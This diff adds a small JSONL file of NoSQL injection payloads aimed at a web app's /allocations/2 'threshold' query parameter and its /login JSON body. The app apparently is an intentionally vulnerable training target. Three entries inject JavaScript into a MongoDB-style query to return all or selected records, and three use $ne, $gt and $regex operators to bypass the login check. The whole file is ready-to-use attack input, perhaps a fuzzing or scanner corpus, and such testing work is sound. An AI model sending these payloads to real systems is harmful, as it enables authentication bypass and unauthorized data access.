@@ -1,0 +1,6 @@
+{"path": "/allocations/2", "method": "GET", "location": "query", "param": "threshold", "raw": "1'; return true; var x='", "decoded": "1'; return true; var x='", "family": "javascript"}
+{"path": "/allocations/2", "method": "GET", "location": "query", "param": "threshold", "raw": "1'; return this.stocks > 0; var x='", "decoded": "1'; return this.stocks > 0; var x='", "family": "javascript"}
+{"path": "/allocations/2", "method": "GET", "location": "query", "param": "threshold", "raw": "1'; return this.userId == 2; var x='", "decoded": "1'; return this.userId == 2; var x='", "family": "javascript"}
+{"path": "/login", "method": "POST", "location": "body-json", "param": "userName", "raw": "{\"$ne\":null}", "decoded": "{\"$ne\":null}", "json": {"userName": {"$ne": null}, "password": {"$ne": null}}, "family": "operator"}
+{"path": "/login", "method": "POST", "location": "body-json", "param": "userName", "raw": "{\"$gt\":\"\"}", "decoded": "{\"$gt\":\"\"}", "json": {"userName": {"$gt": ""}, "password": {"$gt": ""}}, "family": "operator"}
+{"path": "/login", "method": "POST", "location": "body-json", "param": "userName", "raw": "{\"$regex\":\".*\"}", "decoded": "{\"$regex\":\".*\"}", "json": {"userName": {"$regex": ".*"}, "password": {"$regex": ".*"}}, "family": "operator"}
